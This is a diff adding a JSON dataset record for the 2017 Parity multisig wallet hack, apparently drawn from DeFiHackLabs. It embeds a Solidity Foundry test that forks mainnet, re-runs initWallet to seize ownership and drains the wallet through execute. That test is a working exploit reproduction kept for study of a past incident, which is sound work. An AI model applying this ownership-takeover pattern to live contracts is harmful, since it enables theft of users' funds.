@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20170701_parityfirsth",
+  "slug": "parityfirsthack_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Parity_first_hack",
+  "attack_date": "2017-07-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:etherscan.io/address/0xBEc591De75b8699A3Ba52F073428822d0Bfc0D7e#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\n\n// @KeyInfo - Total Lost : 153,037 ETH (~$30M)\n// Attacker : 0xB3764761E297D6f121e79C32A65829Cd1dDb4D32\n// Attack Contract : N/A\n// Vulnerable Contract : 0xBEc591De75b8699A3Ba52F073428822d0Bfc0D7e\n// Attack Tx : https://etherscan.io/tx/0x9dbf0326a03a2a3719c27be4fa69aacc9857fd231a8d9dcaede4bb083def75ec\n// Attack Tx : https://etherscan.io/tx/0xeef10fc5170f669b86c4cd0444882a96087221325f8bf2f55d6188633aa7be7c\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0xBEc591De75b8699A3Ba52F073428822d0Bfc0D7e#code\n\n// @Analysis\n// Post-mortem : https://www.openzeppelin.com/news/on-the-parity-wallet-multisig-hack-405a8c12e8f7\n// Hacking God : https://haseebq.com/a-hacker-stole-31m-of-ether/\n\ninterface IParityWallet {\n    function initWallet(address[] memory _owners, uint256 _required, uint256 _daylimit) external;\n    function execute(address _to, uint256 _value, bytes calldata _data) external;\n    function isOwner(address _addr) external view returns (bool);\n}\n\ncontract ContractTest is Test {\n    address internal constant ATTACKER = 0xB3764761E297D6f121e79C32A65829Cd1dDb4D32;\n    IParityWallet internal constant VICTIM_WALLET = IParityWallet(0xBEc591De75b8699A3Ba52F073428822d0Bfc0D7e);\n    uint256 internal constant FORK_BLOCK = 4_043_799;\n    uint256 internal constant STOLEN_AMOUNT = 82_189_932_605_820_062_911_880;\n\n    function setUp() public {\n        vm.createSelectFork(vm.envString(\"ETH_RPC_URL\"), FORK_BLOCK);\n\n        vm.label(ATTACKER, \"attacker\");\n        vm.label(address(VICTIM_WALLET), \"Parity victim wallet\");\n    }\n\n    function testExploit() public {\n        assertEq(address(VICTIM_WALLET).balance, STOLEN_AMOUNT);\n        assertFalse(VICTIM_WALLET.isOwner(ATTACKER));\n\n        address[] memory owners = new address[](1);\n        owners[0] = ATTACKER;\n\n        vm.startPrank(ATTACKER);\n        VICTIM_WALLET.initWallet(owners, 0, STOLEN_AMOUNT);\n\n        assertTrue(VICTIM_WALLET.isOwner(ATTACKER));\n\n        uint256 attackerBalanceBefore = ATTACKER.balance;\n        VICTIM_WALLET.execute(ATTACKER, STOLEN_AMOUNT, \"\");\n        vm.stopPrank();\n\n        assertEq(address(VICTIM_WALLET).balance, 0);\n        assertEq(ATTACKER.balance - attackerBalanceBefore, STOLEN_AMOUNT);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2017-07/Parity_first_hack_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://haseebq.com/a-hacker-stole-31m-of-ether/",
+      "https://www.openzeppelin.com/news/on-the-parity-wallet-multisig-hack-405a8c12e8f7"
+    ]
+  }
+}
